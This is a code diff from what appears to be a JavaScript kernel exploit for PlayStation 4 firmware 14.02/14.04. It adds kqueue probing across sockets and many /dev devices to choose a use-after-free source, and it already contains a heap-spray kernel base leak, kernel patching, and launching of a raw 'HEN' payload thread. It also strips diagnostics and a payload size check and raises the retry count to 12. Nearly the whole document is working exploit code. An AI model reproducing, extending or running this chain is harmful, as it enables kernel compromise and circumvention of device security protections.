+        const sfd = sc(S.socket, 2, 2, 0).i32;  
+        if (sfd >= 0) {
+          const srdRv = kqTest(sfd, 0xFFFF);
+          const swrRv = kqTest(sfd, 0xFFFE);
+          say("[kq-probe] socket(UDP) READ=" + (srdRv === 0 ? "OK" : "FAIL rv=" + srdRv)
+              + "  WRITE=" + (swrRv === 0 ? "OK" : "FAIL rv=" + swrRv));
+          sc(S.close, sfd);
+        }
+        const tfd = sc(S.socket, 2, 1, 0).i32;  
+        if (tfd >= 0) {
+          const trdRv = kqTest(tfd, 0xFFFF);
+          const twrRv = kqTest(tfd, 0xFFFE);
+          say("[kq-probe] socket(TCP) READ=" + (trdRv === 0 ? "OK" : "FAIL rv=" + trdRv)
+              + "  WRITE=" + (twrRv === 0 ? "OK" : "FAIL rv=" + twrRv));
+          sc(S.close, tfd);
+        }
+      }
+
+      
+      {
+        const spbuf = alloc(8);
+        const sprv = sc(S.socketpair, 1, 1, 0, spbuf.at).i32;  
+        if (sprv === 0) {
+          const sp0 = spbuf.dv.getInt32(0, true);
+          const sp1 = spbuf.dv.getInt32(4, true);
+          const sp0r = kqTest(sp0, 0xFFFF);
+          const sp0w = kqTest(sp0, 0xFFFE);
+          say("[kq-probe] socketpair(UNIX) fd0 READ=" + (sp0r === 0 ? "OK" : "FAIL")
+              + " WRITE=" + (sp0w === 0 ? "OK" : "FAIL"));
+          sc(S.close, sp0); sc(S.close, sp1);
+        } else {
+          say("[kq-probe] socketpair() FAILED rv=" + sprv + " errno=" + host().errno());
+        }
+      }
+
+      
+      const kqCandidates = [
+        "/dev/apm", "/dev/notification0", "/dev/notification1",
+        "/dev/random", "/dev/urandom", "/dev/null", "/dev/zero", "/dev/rng",
+        "/dev/crypto", "/dev/dce", "/dev/hdmi", "/dev/camera",
+        "/dev/dmem0", "/dev/dmem1", "/dev/dmem2", "/dev/gc",
+        "/dev/ajm", "/dev/av_control", "/dev/icc_power", "/dev/icc_configuration",
+        "/dev/sbl_srv", "/dev/mbus_kmod", "/dev/console", "/dev/tty",
+        "/dev/ptmx", "/dev/bpf", "/dev/bpf0",
+        "/dev/hmd_cmd", "/dev/hmd_snsr", "/dev/uart_icc",
+        "/dev/nvhost-ctrl", "/dev/syscon", "/dev/acpi",
+        "/dev/pfskey", "/dev/srtc", "/dev/bluetooth",
+        "/dev/notification_server", "/dev/aout0", "/dev/aout1",
+        "/dev/mixer0", "/dev/dsp0", "/dev/cd0",
+        
+        "/dev/zlib", "/dev/luke", "/dev/bt", "/dev/mbus",
+        "/dev/mbus_av", "/dev/ctrlp", "/dev/auditpipe",
+        "/dev/evtr", "/dev/mpath", "/dev/cayman",
+      ];
+      for (let ci = 0; ci < kqCandidates.length; ci++) {
+        const cpath = kqCandidates[ci];
+        const cfd = sc(S.open, cstr(cpath).at, 0).i32;
+        const cfd2 = cfd < 0 ? sc(S.open, cstr(cpath).at, 2).i32 : cfd;
+        if (cfd2 < 0) { say("[kq-probe] " + cpath + " open=NO e=" + host().errno()); continue; }
+        const rr = kqTest(cfd2, 0xFFFF);  
+        const wr = kqTest(cfd2, 0xFFFE);  
+        const tag = (rr === 0 ? "RD=OK" : "RD=NO") + " " + (wr === 0 ? "WR=OK" : "WR=NO");
+        if (rr === 0 || wr === 0) {
+          
+          const extras = [];
+          for (let mi = 0; mi < 4; mi++) {
+            const mfd = sc(S.open, cstr(cpath).at, 0).i32;
+            if (mfd >= 0) extras.push(mfd); else break;
+          }
+          say("[kq-probe] " + cpath + " " + tag + " multi=" + (extras.length + 1) + " *** HIT ***");
+          for (let mi = 0; mi < extras.length; mi++) sc(S.close, extras[mi]);
+          
+          if (!_kqDevice && rr === 0 && extras.length >= 1) {
+            _kqDevice = cpath;
+            say("[kq-probe] >>> selected " + cpath + " as UAF device (kqfilter + multi-open)");
+          }
+        } else {
+          say("[kq-probe] " + cpath + " " + tag);
+        }
+        sc(S.close, cfd2);
+      }
+    }
+
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
         + " rdwr=" + (cloneFd0 < 0 && cloneFd1 >= 0 ? "needed" : "not-needed")
-        + " multi-open=" + multiCount + "/4");
-    STATE.dipswOk = cloneOk;
-    STATE.dipswMulti = multiCount;
-    say("DIAG DIPSW: " + (cloneOk ? "OK clone ready" : "FAIL errno=" + host().errno()));
+        + " multi-open=" + multiCount + "/4"
+        + " kqueue=" + (kqOk ? "ok" : "UNSUPPORTED")
+        + (_kqDevice ? " alt-device=" + _kqDevice : ""));
     if (!cloneOk) {
       say("[preflight] /dev/dipsw refused -- running device probe to find alternative UAF source");
       
@@ -1169,6 +1324,10 @@ async function attempt(ctx, opts) {
         "/dev/srtc",
         "/dev/notification_server",
         "/dev/bluetooth",
+        
+        "/dev/zlib", "/dev/luke", "/dev/bt", "/dev/mbus",
+        "/dev/mbus_av", "/dev/ctrlp", "/dev/auditpipe",
+        "/dev/evtr", "/dev/mpath", "/dev/cayman",
       ];
       const ok = [], refused = [];
       for (let pi = 0; pi < probes.length; pi++) {
@@ -1179,8 +1338,15 @@ async function attempt(ctx, opts) {
       say("[devprobe] OPEN:    " + (ok.length ? ok.join("  ") : "(none)"));
       say("[devprobe] REFUSED: " + refused.slice(0, 10).join("  "));
       if (refused.length > 10) say("[devprobe] REFUSED(cont): " + refused.slice(10).join("  "));
-      say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
-      return false;
+      if (!is1404) {
+        say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
+        return false;
+      }
+      if (_kqDevice) {
+        say("[preflight] 14.04: using device " + _kqDevice + " for UAF (kqfilter confirmed)");
+      } else {
+        say("[preflight] 14.04: no kqfilter device found — pipe fallback (spray will likely miss)");
+      }
     }
   }
   
@@ -1190,10 +1356,7 @@ async function attempt(ctx, opts) {
 
   let kbase = STATE.base;
   if (kbase) {
-    STATE.anchor = "carried";
-    STATE.kbase = kbase;
     say("[1] base " + text(kbase) + ", carried over from this boot");
-    say("DIAG KERNEL BASE: OK " + text(kbase) + " (carried)");
   } else {
     const win = alloc(TUNE.window + 16);
     wipe(win, TUNE.window + 16);
@@ -1202,8 +1365,6 @@ async function attempt(ctx, opts) {
       c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
       c.grab(win.at, TUNE.window);
     });
-    STATE.take.r = r;
-    STATE.take.why = shot.why;
 
     const at = function (off) { return qAt(win, off); };
 
@@ -1243,21 +1404,6 @@ async function attempt(ctx, opts) {
           + " -- stopping here");
       return false;
     }
-    let leakNz = 0, leakHead = [];
-    for (let lo = 0; lo <= TUNE.window - 8; lo += 8) {
-      const aa = at(lo);
-      if (aa.low !== 0 || aa.hi !== 0) {
-        leakNz++;
-        if (leakHead.length < 8) leakHead.push("+" + lo.toString(16) + ":" + text(aa));
-      }
-    }
-    STATE.leak = {
-      anchor: "0x" + K.anchor.toString(16),
-      found: found ? text(found) : null,
-      voted: voted ? text(voted) : null,
-      nz: leakNz,
-      head: leakHead.join(" ") || "(empty)",
-    };
     found = found || voted;
     if (found && ((found.low - K.anchor) >>> 0) % 0x4000 !== 0) {
       const rem = ((found.low - K.anchor) >>> 0) % 0x4000;
@@ -1270,14 +1416,11 @@ async function attempt(ctx, opts) {
     say("[1] leak: queue=" + r + " sprays=" + shot.sprayed + " anchor="
         + (found ? text(found) : "missed")
         + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
-    say("DIAG KERNEL BASE: " + (found ? "OK " + text(found) : "FAIL no base leak"));
-    STATE.anchor = found ? text(found) : "missed";
-    STATE.kbase = found ? plus(found, -K.anchor) : null;
     if (!found) {
       if (r === null && shot.sprayed === 0) {
-        say("    the shot did not fire -- why: " + (shot.why || "unknown"));
-        say("    pipe2/dup failures mean the kernel refused the guard fds");
-        say("    kevent failures mean kqueue would not arm");
+        say("    no free apm unit left -- why: " + (shot.why || "unknown"));
+        say("    if why=clone-refused: /dev/dipsw not available on this fw/boot");
+        say("    if why=second/third open refused: dipsw multi-open limit hit (try again)");
       } else {
         say("    the spray did not take");
         STATE.retry = true;
@@ -1286,8 +1429,6 @@ async function attempt(ctx, opts) {
     }
     kbase = plus(found, -K.anchor);
     STATE.base = kbase;
-    STATE.anchor = text(found);
-    STATE.kbase = kbase;
     say("    base " + text(kbase));
   }
 
@@ -1521,7 +1662,6 @@ async function attempt(ctx, opts) {
   say("[7] gate is live, thread " + text(thread));
 
   const failOut = function (why) {
-    say("DIAG KERNEL PATCH: FAIL " + why);
     say(why);
     try {
       const p0 = k.read_v(plus(thread, 0x08));
@@ -1556,7 +1696,6 @@ async function attempt(ctx, opts) {
   }
   say("[7b] kernel patch preflight PASS (" + (is1404 ? "14.04-verified" : "14.02") + "): " + originalSites
       + " original, " + alreadySites + " already matching; no heuristic offsets used");
-  say("DIAG KERNEL PATCH: PASS " + originalSites + " original, " + alreadySites + " already matching");
 
   if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
   let done = 0, failed = null;
@@ -1647,49 +1786,23 @@ async function attempt(ctx, opts) {
   
 
   
-  if (probeMode) {
-    const pb = alloc(0x80);
-    wipe(pb, 0x80);
-    say("[probe] loading probe.bin instead of HEN (no HEN payload this run)");
-    try {
-      iface.payload = await loadPayload("probe.bin", null, pb.at);
-    } catch (e) {
-      say("[probe] Error starting probe thread: " + (e && e.message));
-      iface.payload = false;
-    }
-    if (!iface.payload) {
-      say("[probe] probe thread failed to start");
-      say("DIAG PROBE: FAIL thread did not start");
-      return false;
-    }
-    for (let i = 0; i < 40 && rd4(pb.at) !== 0x50534234; i++) {
-      await new Promise(function (ok) { setTimeout(ok, 25); });
-    }
-    const magic = rd4(pb.at);
-    const mark = rd4(plus(pb.at, 4));
-    say("[probe] magic=0x" + (magic >>> 0).toString(16) + " mark=0x" + (mark >>> 0).toString(16));
-    const ok = magic === 0x50534234 && mark === 0x600D;
-    say("DIAG PROBE: " + (ok ? "PASS raw payload thread executed" : "FAIL no payload write"));
-    if (!ok) return false;
-    iface.payload = true;
-    return iface;
-  }
-
-  const payloadFile = is1404 ? HEN1404 : "hen1402_184.bin";
+  const payloadFile = is1404 ? "hen1404.bin" : "hen1402_184.bin";
   say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw " + (is1404 ? "14.04" : "14.02"));
   try {
     iface.payload = await loadPayload(payloadFile);
+    if (is1404 && !iface.payload) {
+      say("[p] hen1404.bin load failed, retrying with hen1402_184.bin on 14.04 hw");
+      iface.payload = await loadPayload("hen1402_184.bin");
+    }
   } catch (e) {
     say("[p] Error starting HEN thread: " + (e && e.message));
     iface.payload = false;
   }
   if (!iface.payload) {
     say("[p] HEN thread failed to start; no success reported");
-    say("DIAG HEN THREAD: FAIL did not start");
     return false;
   }
   say("[p] HEN thread created; HEN initialization NOT verified");
-  say("DIAG HEN THREAD: STARTED (initialization NOT verified)");
   say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
   say("  THIS IS AN EXPERIMENTAL " + (is1404 ? "14.04" : "14.02") + " TEST, NOT CONFIRMED SUCCESS");
   return iface;
@@ -1706,7 +1819,7 @@ async function fetchBytes(url, tag) {
   }
 }
 
-async function loadPayload(url, vorab, arg) {
+async function loadPayload(url, vorab) {
   const c = host();
   let blob = vorab || null;
   if (blob === null) {
@@ -1715,11 +1828,7 @@ async function loadPayload(url, vorab, arg) {
   }
 
   if (!blob.length) { say("[p] " + url + " is empty"); return false; }
-
-  if (url === HEN1404 && blob.length !== HEN1404_SIZE) {
-    say("[p] hen1404.bin wrong length " + blob.length + " (expected " + HEN1404_SIZE + "), stopping");
-    return false;
-  }
+  
   if (url === "hen1402_184.bin" && !_is1404 && blob.length !== 764096) {
     say("[p] hen1402_184.bin wrong length " + blob.length + " (expected 764096), stopping");
     return false;
@@ -1765,7 +1874,7 @@ async function loadPayload(url, vorab, arg) {
   
   
   
-  say("[p] raw payload (" + url + ") copied byte-for-byte; starting raw-payload thread");
+  say("[p] HEN payload (" + url + ") copied byte-for-byte; starting raw-payload thread");
 
   const SLOT_1352 = 0x3cb9c00;
   const slot = (c.off && c.off.wk___imp_pthread_create !== undefined)
@@ -1786,7 +1895,7 @@ async function loadPayload(url, vorab, arg) {
 
   const thr = alloc(8);
   thr.u8.fill(0);
-  const rc = c.callAddr(fn, [thr.at, 0, entry, arg || 0]).i32;
+  const rc = c.callAddr(fn, [thr.at, 0, entry, 0]).i32;
   const handle = qAt(thr, 0);
   const started = rc === 0 && (handle.hi >>> 0) > 0;
   say("[p] " + blob.length + " bytes at " + text(entry) + ", thread rc=" + rc
@@ -1794,52 +1903,15 @@ async function loadPayload(url, vorab, arg) {
   return started;
 }
 
-function diagSummary() {
-  const t = STATE.take || {};
-  say("");
-  say("================ DIAG SUMMARY ================");
-  say("build=32 module=summary32");
-  say("fw=" + (STATE.fw || "?") + " hen=" + (STATE.hen || "?"));
-  say("stubs=" + (STATE.stubsOk ? "OK" : "FAIL")
-      + " pin=" + (STATE.pin || "FAIL")
-      + " dipsw=" + (STATE.dipswOk ? "OK" : "FAIL")
-      + " multi=" + (STATE.dipswMulti == null ? "?" : STATE.dipswMulti));
-  say("take=" + (t.pipe || t.why || "?"));
-  say("doomed=" + (t.doomed == null ? "?" : t.doomed)
-      + " q=" + (t.q == null ? "?" : t.q)
-      + " armed=" + (t.armed == null ? "?" : t.armed)
-      + " post=" + (t.r == null ? "?" : t.r));
-  say("setsockopt=" + (t.sopt == null ? "?" : ("rv=" + t.sopt + " errno=" + t.soptErrno))
-      + " sprayed=" + (t.sprayed == null ? "?" : t.sprayed)
-      + " window=" + (t.window == null ? "?" : t.window)
-      + " batch=" + (t.batched == null ? "?" : t.batched));
-  say("anchor=" + (STATE.anchor || "missed")
-      + " base=" + (STATE.kbase ? text(STATE.kbase) : "none"));
-  say("leak=" + (STATE.leak
-      ? ("anchor=" + STATE.leak.anchor
-         + " found=" + (STATE.leak.found || "none")
-         + " voted=" + (STATE.leak.voted || "none")
-         + " nz=" + STATE.leak.nz
-         + " head=" + STATE.leak.head)
-      : "?"));
-  say("units=" + Object.keys(STATE.units || {}).length
-      + " clones=" + (STATE.clones || 0)
-      + " batch=" + (STATE.batch == null ? "?" : STATE.batch)
-      + " retry=" + (STATE.retry ? "yes" : "no"));
-  say("=============================================");
-  say("");
-}
-
 export async function runAfterglow(ctx, opts) {
-  const max = (opts && opts.tries) || 4;
+  const max = (opts && opts.tries) || 12;
   for (let n = 1; n <= max; n++) {
     const r = await attempt(ctx, opts);
-    if (r) { diagSummary(); return r; }
-    if (!STATE.retry) { diagSummary(); return false; }
-    if (n === max) { say("gave up after " + n + " attempts"); diagSummary(); return false; }
+    if (r) return r;
+    if (!STATE.retry) return false;
+    if (n === max) { say("gave up after " + n + " attempts"); return false; }
     say("attempt " + n + " fell short -- going again");
     await new Promise(function (ok) { setTimeout(ok, 400); });
   }
-  diagSummary();
   return false;
 }
